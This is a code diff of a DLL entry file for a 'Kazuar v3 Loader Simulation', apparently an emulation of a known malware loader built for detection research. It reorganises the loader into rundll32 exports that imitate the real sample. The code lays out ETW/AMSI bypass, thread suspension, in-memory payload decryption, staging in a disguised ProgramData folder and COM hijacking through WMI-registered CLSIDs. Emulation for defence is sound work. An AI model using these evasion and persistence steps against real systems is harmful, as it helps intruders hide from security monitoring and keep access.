@@ -1,15 +1,15 @@
 // dllmain.c — Kazuar v3 Loader Simulation Entry Point
+// Exports: Fxmbrfqx, Qtupnngh, Iotnj, Waoqmz (matching blog analysis)
 #include "global.h"
 
 #define STAGING_DIR   L"C:\\ProgramData\\WindowsSupport\\Packages\\Drivers"
 #define PAYLOAD_NAME  L"jtjdypzmb.yqg"
 #define PAYLOAD_PATH  STAGING_DIR L"\\" PAYLOAD_NAME
 
-void ExecuteStage1Payload(void) {
+static void ExecuteStage1Payload(void) {
     DebugLog("[Stage1] === COM Payload Operations ===");
 
 #ifdef ENABLE_DECRYPT_PAYLOAD
-    // Step A: Decrypt payload in memory
     BYTE* pDecrypted = NULL;
     DWORD cbDecrypted = 0;
     WCHAR wszPath[MAX_PATH];
@@ -20,19 +20,16 @@ void ExecuteStage1Payload(void) {
 #endif
 
 #ifdef ENABLE_WMI_REGISTRY
-    // Step B: Copy ADODB.Stream reg via WMI
     CopyADODBStreamRegistration();
 #endif
 
 #ifdef ENABLE_COM_FOLDER
-    // Step C: Create staging folder via Shell COM
     CreateFolderViaCOM(L"C:\\ProgramData", L"WindowsSupport");
     CreateFolderViaCOM(L"C:\\ProgramData\\WindowsSupport", L"Packages");
     CreateFolderViaCOM(L"C:\\ProgramData\\WindowsSupport\\Packages", L"Drivers");
 #endif
 
 #ifdef ENABLE_ADODB_WRITE
-    // Step D: Write payload via ADODB.Stream
     {
 #ifdef ENABLE_DECRYPT_PAYLOAD
         if (pDecrypted && cbDecrypted > 0) {
@@ -47,14 +44,12 @@ void ExecuteStage1Payload(void) {
 #endif
 
 #ifdef ENABLE_WMI_REGISTRY
-    // Step E: Register 3 COM CLSIDs via WMI
     RegisterCOMClass(L"{D6BCEDD7-8E53-4769-9826-24954C975AAC}", PAYLOAD_PATH);
     RegisterCOMClass(L"{045CE7DB-2160-4067-BB86-0D54E20FA95D}", PAYLOAD_PATH);
     RegisterCOMClass(L"{5806CA31-7A57-4125-AC69-4D597BD5FE38}", PAYLOAD_PATH);
 #endif
 
 #ifdef ENABLE_COM_ACTIVATE
-    // Step F: Activate COM classes
     ActivateCOMClasses();
 #endif
 
@@ -65,18 +60,23 @@ void ExecuteStage1Payload(void) {
     DebugLog("[Stage1] === Done ===");
 }
 
+// --- DllMain: minimal init ---
 BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved) {
-    if (fdwReason != DLL_PROCESS_ATTACH)
-        return TRUE;
+    if (fdwReason == DLL_PROCESS_ATTACH)
+        DebugLog("====== hpbprndiLOC.dll loaded (DllMain) ======");
+    return TRUE;
+}
 
-    DebugLog("====== Kazuar v3 Loader — Stage 1 ======");
+// --- Export: Qtupnngh — Main entry (full Stage 1 flow) ---
+// rundll32 usage: rundll32.exe hpbprndiLOC.dll,Qtupnngh
+__declspec(dllexport)
+void CALLBACK Qtupnngh(HWND hwnd, HINSTANCE hinst, LPSTR lpszCmdLine, int nCmdShow) {
+    DebugLog("====== Kazuar v3 Loader — Stage 1 (Qtupnngh) ======");
 
-    // Step 0: Suspend threads
 #ifdef ENABLE_THREAD_SUSPEND
     SuspendOtherThreads();
 #endif
 
-    // Step 1: Patchless ETW/AMSI bypass
 #if defined(ENABLE_ETW_BYPASS) || defined(ENABLE_AMSI_BYPASS)
     BOOL bEtw = FALSE, bAmsi = FALSE;
 #ifdef ENABLE_ETW_BYPASS
@@ -88,7 +88,6 @@ BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved) {
     SetupPatchlessBypass(bEtw, bAmsi);
 #endif
 
-    // Step 2: Control Flow Redirection
 #ifdef ENABLE_CONTROL_FLOW_REDIRECT
     TargetFunction();
     g_pTargetAddress = (UINT_PTR)SearchTargetAddress((LPCVOID)g_pNearTargetAddress);
@@ -111,5 +110,32 @@ done:
 #endif
 
     DebugLog("====== Stage 1 done ======");
-    return TRUE;
+}
+
+// --- Export: Fxmbrfqx — Thread suspend/resume ---
+// rundll32 usage: rundll32.exe hpbprndiLOC.dll,Fxmbrfqx
+__declspec(dllexport)
+void CALLBACK Fxmbrfqx(HWND hwnd, HINSTANCE hinst, LPSTR lpszCmdLine, int nCmdShow) {
+    DebugLog("[Fxmbrfqx] Thread suspend entry");
+#ifdef ENABLE_THREAD_SUSPEND
+    SuspendOtherThreads();
+    DebugLog("[Fxmbrfqx] Threads suspended — sleeping 3s for demo");
+    Sleep(3000);
+    ResumeOtherThreads();
+    DebugLog("[Fxmbrfqx] Threads resumed");
+#else
+    DebugLog("[Fxmbrfqx] Thread suspend disabled in this build");
+#endif
+}
+
+// --- Export: Iotnj — Stub (observed in blog, purpose unknown) ---
+__declspec(dllexport)
+void CALLBACK Iotnj(HWND hwnd, HINSTANCE hinst, LPSTR lpszCmdLine, int nCmdShow) {
+    DebugLog("[Iotnj] Export called (stub)");
+}
+
+// --- Export: Waoqmz — Stub (observed in blog, purpose unknown) ---
+__declspec(dllexport)
+void CALLBACK Waoqmz(HWND hwnd, HINSTANCE hinst, LPSTR lpszCmdLine, int nCmdShow) {
+    DebugLog("[Waoqmz] Export called (stub)");
 }
